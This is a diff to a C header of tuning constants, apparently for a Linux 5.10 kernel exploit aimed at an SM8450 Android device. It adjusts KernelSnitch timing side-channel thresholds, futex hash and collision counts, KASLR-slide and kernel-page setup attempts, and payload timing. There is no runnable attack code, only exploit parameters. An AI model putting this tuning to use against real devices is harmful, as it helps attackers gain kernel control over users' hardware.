@@ -263,12 +263,22 @@
 /* ---- v5.10 struct size overrides (included before common.h) ---- */
 #define MM_STRUCT_SZ       960    /* 0x3C0: v5.10 mm_struct slab size */
 #define MM_CPU_PARTIAL     13     /* mm_cachep->cpu_partial on 5.10 */
-#define KSNITCH_COLLISIONS 6
+#define KSNITCH_COLLISIONS 4
+/* KernelSnitch timing-side-channel robustness (see gts9u baseline-noise fix):
+ * 8 baseline samples with quantile 1 avoids a spike being mistaken for the
+ * approx_time floor; 3 consecutive confirmations gate collisions. */
+#define KERNELSNITCH_VERBOSE 1
+#define KERNELSNITCH_MTE_ENABLED 0
+#define KERNELSNITCH_THRESHOLD_MULT 10
+#define KERNELSNITCH_BASELINE_SAMPLES 8
+#define KERNELSNITCH_BASELINE_QUANTILE 1
 /* futex_init = roundup_pow_of_two(256 * num_possible_cpus()) = 2048
  * (SM8450 has 8 physical cores; 2048 matches the kernel futex hash size). */
 #define KERNELSNITCH_FUTEX_HASH_SIZE 2048
 
 #if defined(APP_PAYLOAD) && APP_PAYLOAD
+#define SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS 4
+#define FOPS_KERNEL_PAGE_SETUP_ATTEMPTS 4
 #define ROUTE_WAIT_SECONDS 8
 #define PSELECT_ENTER_DELAY_USEC 50000
 #define SLIDE_PSELECT_TIMEOUT_NSEC 500000000L
@@ -279,7 +289,7 @@
 #define SLIDE_PSELECT_WCHAN_CONFIRMATIONS 3
 #define APP_PSELECT_POST_GUARD_AGE_CHECK 1
 #define APP_PSELECT_TRIGGER_MAX_AGE_USEC 150000
-#define SLIDE_KSNITCH_APPENDED_FUTEXES 1024
+#define SLIDE_KSNITCH_APPENDED_FUTEXES 2048
 #define SLIDE_KSNITCH_REPEAT_MEASUREMENT 64
 #define SLIDE_KSNITCH_AVERAGE 8
 #define SLIDE_BANK_SLOTS 4
